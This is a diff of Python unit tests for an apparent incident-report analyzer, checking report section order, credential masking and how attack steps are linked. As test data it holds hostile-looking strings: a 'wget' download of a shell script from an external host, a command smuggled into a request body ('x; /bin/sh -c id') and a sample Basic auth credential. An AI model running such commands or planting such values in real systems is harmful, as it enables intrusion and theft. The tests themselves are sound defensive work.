@@ -81,23 +81,67 @@ class IncidentReportTest(unittest.TestCase):
     def test_layers_from_the_forest_to_the_trees(self):
         for name, text in self.both():
             with self.subTest(name):
-                pos = [text.find(h) for h in ("Situation", "Chain of phases", "Steps", "Indicators",
+                pos = [text.find(h) for h in ("Summary", "Timeline", "Steps", "Context", "Indicators",
                                               "Recommended actions", "Scope and limits")]
                 self.assertTrue(all(p >= 0 for p in pos), pos)
                 self.assertEqual(pos, sorted(pos))
 
-    def test_situation_names_the_date_the_attack_and_the_entry_point(self):
+    def summary_of(self, text):
+        return text[text.find("Summary"):text.find("Timeline")]
+
+    def test_summary_names_the_entry_point(self):
         for name, text in self.both():
             with self.subTest(name):
-                sit = text[text.find("Situation"):text.find("Chain of phases")]
-                self.assertIn("2026-10-21", sit)
-                self.assertIn("SQL injection", sit)
-                self.assertIn("probable entry point", sit.lower())
-                self.assertIn("web-01", sit)
-                # how far it reached: what it most likely triggered, and how each step links on
-                self.assertIn("Command injection", sit)
-                self.assertIn(EXT, sit)
-                self.assertNotIn("1 later step link back", sit)
+                line = next(x for x in self.summary_of(text).splitlines() if "How it started" in x)
+                self.assertIn("2026-10-21", line)
+                self.assertIn("SQL injection", line)
+                self.assertIn("web-01", line)
+                self.assertIn("probable entry point", line)
+
+    def test_summary_answers_what_ran_leaked_and_left(self):
+        # owner, 2026-12-10: tell how it was compromised, whether credentials leaked or only remote commands ran,
+        # and what suspicious activity it triggered
+        for name, text in self.both():
+            with self.subTest(name):
+                lines = self.summary_of(text).splitlines()
+
+                def line(label):
+                    return next(x for x in lines if label in x)
+                self.assertIn("Command injection", line("Commands run"))
+                self.assertIn("web-01", line("Commands run"))
+                self.assertIn("db_password", line("Credentials in clear"))
+                self.assertIn("private key", line("Credentials in clear"))
+                self.assertIn("after the first command", line("Credentials in clear"))
+                self.assertIn("Dump, archive or upload tool", line("Data taken out"))
+                self.assertIn("ET WEB_SERVER SQL Injection Attempt", line("IDS alerts"))
+                self.assertNotIn("Not seen", self.summary_of(text))
+
+    def test_summary_shows_the_command_that_ran(self):
+        # whether only remote commands ran is read from the command itself, not from a count of patterns
+        for name, text in self.both():
+            with self.subTest(name):
+                cmd = next(x for x in self.summary_of(text).splitlines() if "Commands run" in x)
+                self.assertIn(html.escape(f"wget http://{EXT}/x.sh") if name == "html" else f"wget http://{EXT}/x.sh",
+                              cmd)
+
+    def test_a_single_moment_is_one_time_not_a_range(self):
+        for name, text in self.both():
+            with self.subTest(name):
+                cmd = next(x for x in self.summary_of(text).splitlines() if "Commands run" in x)
+                self.assertIn("at 2026-10-21 17:20:00 UTC", cmd)
+                self.assertNotIn("to 2026-10-21 17:20:00 UTC", cmd)
+                self.assertIn("when: 2026-10-21 17:00:00 UTC; 1 event", text)
+
+    def test_spikes_and_new_sources_are_context_not_steps(self):
+        for name, text in self.both():
+            with self.subTest(name):
+                steps = text[text.find("## Steps") if name == "md" else text.find("Steps"):text.find("Context")]
+                self.assertNotIn("Event spike", steps)
+                self.assertNotIn("New source", steps)
+                ctx = text[text.find("Context"):text.find("Indicators")]
+                self.assertIn("Event spike", ctx)
+                self.assertIn("New source", ctx)
+                self.assertIn("the context table", self.summary_of(text))
 
     def test_volume_in_bytes_not_events(self):
         for name, text in self.both():
@@ -108,9 +152,8 @@ class IncidentReportTest(unittest.TestCase):
     def test_phases_in_kill_chain_order(self):
         for name, text in self.both():
             with self.subTest(name):
-                chain = text[text.find("Chain of phases"):text.find("Steps")]
-                order = ["Initial access", "Execution", "Credential access", "Collection and exfiltration",
-                         "Spread and follow-on activity"]
+                chain = text[text.find("Timeline"):text.find("Steps")]
+                order = ["Initial access", "Execution", "Credential access", "Collection and exfiltration"]
                 pos = [chain.find(p) for p in order]
                 self.assertTrue(all(p >= 0 for p in pos), list(zip(order, pos)))
                 self.assertEqual(pos, sorted(pos))
@@ -118,7 +161,7 @@ class IncidentReportTest(unittest.TestCase):
     def test_links_state_their_evidence(self):
         for name, text in self.both():
             with self.subTest(name):
-                steps = text[text.find("Steps"):text.find("Indicators")]
+                steps = text[text.find("Steps"):text.find("Context")]
                 # the command injection and the upload both hold EXT: the only "most likely" link
                 self.assertEqual(len(re.findall(r"most likely led to", steps)), 1, steps)
                 line = next(x for x in steps.splitlines() if "most likely led to" in x)
@@ -193,6 +236,58 @@ class IncidentReportTest(unittest.TestCase):
         self.assertIn("<details", self.html_raw)
 
 
+class EvidenceTextTest(unittest.TestCase):
+    """Field digest, 2026-12-10: an Authorization header kept its credential (the scheme word was masked), and a
+    match followed by one long token showed no context at all."""
+
+    def test_the_credential_after_an_auth_scheme_is_masked(self):
+        from voyager.analyzers import incident
+        cred = "dXNlcjpwYXNzd29yZDEyMzQ1Njc4OTA="
+        for text in (f"curl -H 'Authorization: Basic {cred}' https://example.com/",
+                     f'"authorization":"Bearer {cred}"', f"header Bearer {cred} sent"):
+            with self.subTest(text=text):
+                out = incident.mask(text)
+                self.assertNotIn(cred, out)
+                self.assertIn("****", out)
+
+    def test_a_match_outside_the_request_line_is_not_the_request(self):
+        # field digest: a command in a POST body showed as "/v1/chat/completions in the request"
+        from voyager.analyzers import incident
+        raw = 'POST /v1/chat/completions HTTP/1.1 body={"cmd":"x; /bin/sh -c id"}'
+        payload, where = incident.isolate(raw, "web.cmd")
+        self.assertIn("/bin/sh -c id", payload)
+        self.assertNotIn("/v1/chat/completions", payload)
+        self.assertEqual(where, "")
+
+    def test_context_kept_when_no_space_follows_the_match(self):
+        from voyager.analyzers import incident
+        text = "x /bin/bash," + ",".join(f"arg{i}" for i in range(40))
+        out = incident.excerpt(text, "web.cmd")
+        self.assertIn("/bin/bash,arg0,arg1", out)
+        self.assertLess(len(out), len(text))
+
+
+class SummaryPartsTest(unittest.TestCase):
+    def step(self, n, title, patterns=()):
+        return {"n": n, "f": {"title": title, "t0": 0}, "patterns": [{"items": [(p, 1, 0) for p in patterns]}]}
+
+    def test_a_link_names_its_most_specific_indicator_and_counts_the_rest(self):
+        from voyager.analyzers import incident
+        s = self.step(2, "Command injection")
+        s["link"] = {"kind": "indicator", "step": self.step(1, "SQL injection"), "gap": 600,
+                     "shared": ["203.0.113.9", "198.51.100.1", "example.org"]}
+        text = incident.link_sentence(s)
+        self.assertIn("both hold 203.0.113.9 and 2 other shared indicators (listed under indicators).", text)
+        self.assertNotIn("198.51.100.1", text)
+
+    def test_credential_kinds_are_named_from_the_masked_evidence(self):
+        from voyager.analyzers import incident
+        s = self.step(1, "Credentials in clear", ["curl -H 'Authorization: Basic ****' http://example.org/",
+                                                   "key AKIA**** app_pass=****", "[key material removed]"])
+        self.assertEqual(incident.cred_kinds([s]),
+                         ["Authorization header", "app_pass", "access key ID", "private key"])
+
+
 class NoLinkTest(unittest.TestCase):
     def test_earliest_sign_when_nothing_links(self):
         tmp = tempfile.mkdtemp()
@@ -206,10 +301,13 @@ class NoLinkTest(unittest.TestCase):
         an = analyzers.discover(None)["incident"]
         an.analyze(an.events(ed), out, {"entities_dir": str(ed)})
         md = (out / "incident_report.md").read_text(encoding="utf-8")
-        sit = md[md.find("Situation"):md.find("Chain of phases")]
+        sit = md[md.find("Summary"):md.find("Timeline")].replace("**", "")
         self.assertIn("earliest sign", sit)
-        self.assertIn("no link", sit)
+        self.assertIn("no later step links", sit)
         self.assertNotIn("most likely led to", md)
+        # generic: an investigation without commands or credentials says so in one line, no empty answers
+        self.assertIn("Not seen: commands run, credentials in clear.", sit)
+        self.assertNotIn("Commands run:", sit)
 
     def test_empty_store_still_writes_a_report(self):
         tmp = tempfile.mkdtemp()
